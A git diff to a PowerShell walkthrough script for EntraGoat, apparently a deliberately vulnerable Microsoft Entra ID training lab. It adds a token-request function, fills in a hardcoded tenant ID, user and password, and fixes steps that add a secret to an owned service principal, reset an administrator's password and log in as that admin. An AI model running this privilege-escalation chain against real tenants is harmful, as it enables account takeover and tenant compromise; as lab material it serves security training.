@@ -51,6 +51,102 @@ ________________________________________________________________________________
 Requires: Get-MSGraphTokenWithUsernamePassword function from BARK (https://github.com/BloodHoundAD/BARK)
 you must have the function/BARK toolkit loaded in PS memory to use this function but other tools (or Connect-MgGraph) can be used as well.
 #>
+Function Get-MSGraphTokenWithUsernamePassword {
+    <#
+    .SYNOPSIS
+        Requests an MS Graph JWT from STS. This will not correctly handle conditional access prompts.
+
+        Author: Andy Robbins (@_wald0)
+        License: GPLv3
+        Required Dependencies: None
+
+    .DESCRIPTION
+        Requests an MS Graph JWT from STS. This will not correctly handle conditional access prompts.
+
+    .PARAMETER Username
+        A UPN-formatted Entra username.
+
+    .PARAMETER Password
+        The clear-text password of the Entra user.
+
+    .EXAMPLE
+        $MSGraphToken = Get-EntraRefreshTokenWithUsernamePassword `
+            -Username myuser@contoso.onmicrosoft.com `
+            -Password MyClearT3xtPassw0rd `
+            -TenantID "197394d9-7065-43d2-8dc8-c63c1349abb0"
+
+        Description
+        -----------
+        Attempt to retrieve an MS Graph token for the myuser@contoso.onmicrosoft.com user, specifying the tenant ID of 197394d9-7065-43d2-8dc8-c63c1349abb0
+
+        
+    .EXAMPLE
+        $RefreshToken = Get-EntraRefreshTokenWithUsernamePassword `
+            -Username myuser@contoso.onmicrosoft.com `
+            -Password MyClearT3xtPassw0rd `
+            -TenantID "197394d9-7065-43d2-8dc8-c63c1349abb0" `
+            -ClientID "5c89cae2-2488-4e79-81d5-d9921b1437f1"
+
+        Description
+        -----------
+        Attempt to retrieve an MS Graph token for the myuser@contoso.onmicrosoft.com user, specifying the tenant ID of 197394d9-7065-43d2-8dc8-c63c1349abb0,
+        but specifying a client ID of "5c89cae2-2488-4e79-81d5-d9921b1437f1" instead.
+
+    .LINK
+        https://learn.microsoft.com/en-us/entra/identity-platform/v2-oauth-ropc
+    #>
+    [cmdletbinding()]
+    param(
+        [Parameter(Mandatory = $True)]
+        [string]
+        $Username,
+
+        [Parameter(Mandatory = $True)]
+        [string]
+        $Password,
+
+        [Parameter(Mandatory = $True)]
+        [string]
+        $TenantID,
+
+        [Parameter(Mandatory = $False)]
+        [string]
+        $ClientID ="1b730954-1685-4b74-9bfd-dac224a7b894",
+
+        [Parameter(Mandatory = $False)]
+        [Switch]
+        $UseCAE
+    )
+
+    $Body = @{
+        Grant_Type    =   "password"
+        Scope         =   "https://graph.microsoft.com/.default"
+        Username      =   $Username
+        Password      =   $Password
+        Client_ID     =   $ClientID
+    }
+
+    if ($UseCAE) {
+        $Claims = (
+            @{
+                "access_token" = @{
+                    "xms_cc" = @{
+                        "values" = @(
+                            "cp1"
+                        )
+                    }
+                }
+            } | ConvertTo-Json -Compress -Depth 3 )
+        $Body.Add("claims", $Claims)
+    }
+
+    $Token = Invoke-RestMethod `
+        -URI    "https://login.microsoftonline.com/$TenantId/oauth2/v2.0/token" `
+        -Method POST `
+        -Body   $Body
+
+    $Token
+}
 
 function Find-OwnedServicePrincipals {
     param([string]$UserId)
@@ -114,8 +210,8 @@ function Get-ServicePrincipalRoles {
 }
 
 # Configuration settings for convenience
-$tenantId = "[YOUR-TENANT-ID]"
-$UPN = "david.martinez@[YOUR-TENANT-DOMAIN-NAME].onmicrosoft.com"
+$tenantId = "0f701621-b47e-4c82-923c-cf23af3910b5" # change this
+$UPN = "david.martinez@trinurofastgmail.onmicrosoft.com" # change this
 $password = "GoatAccess!123"
 
 
@@ -146,7 +242,9 @@ foreach ($sp in $ownedSPs) {
 }
 
 # Save the SP object ID
-$targetSPId = $ownedSPs | Where-Object { $_.DisplayName -eq "HR Analytics Dashboard"} | Select-Object -First 1 -ExpandProperty Id
+$targetSPId = $ownedSPs | Where-Object { $_.DisplayName -eq "Finance Analytics Dashboard"} | Select-Object -First 1 -ExpandProperty Id
+# client id contains the app id 
+$clientId = $ownedSPs | Where-Object { $_.DisplayName -eq "Finance Analytics Dashboard"} | Select-Object -First 1 -ExpandProperty AppId # Add this to upstream
 
 # Step 3: Since we own the SP, we can add a secret to it
 $secretDescription = "EntraGoat-Secret-$(Get-Date -Format 'yyyyMMdd-HHmmss')"
@@ -154,6 +252,7 @@ $passwordCredential = @{
     DisplayName = $secretDescription
     EndDateTime = (Get-Date).AddYears(1)
 }
+
 
 $newSecret = Add-MgServicePrincipalPassword -ServicePrincipalId $targetSPId -PasswordCredential $passwordCredential
 
@@ -164,10 +263,12 @@ $clientSecret = $newSecret.SecretText
 Disconnect-MgGraph
 
 # Step 4: Authenticate as the SP
+# Client ID must be the ID of the SP
 $secureSecret = ConvertTo-SecureString -String $clientSecret -AsPlainText -Force
-$credential = New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList $clientId, $secureSecret
-Connect-MgGraph -TenantId $tenantId -ClientSecretCredential $credential
+$credential = New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList $clientId, $secureSecret # client id was not defined
 
+Connect-MgGraph -TenantId $tenantId -ClientSecretCredential $credential # if this does not work, run this single line again
+Write-Host "Success!"
 # Verify SP authentication
 Get-MgContext
 
@@ -198,6 +299,8 @@ $newAdminPassword
 Disconnect-MgGraph
 
 # Step 6: Authenticate as the compromised admin
+# If the next 4 lines trigger an error about mfa, just use Connect-MgGraph and log in the normal way
+# It seems like Azure force MFA for all Global Admins?
 $adminToken = Get-MSGraphTokenWithUsernamePassword -Username $targetAdmin.UserPrincipalName -Password $newAdminPassword -TenantID $tenantId
 $adminAccessToken = $adminToken.access_token
 $SecureAdminToken = ConvertTo-SecureString $adminAccessToken -AsPlainText -Force
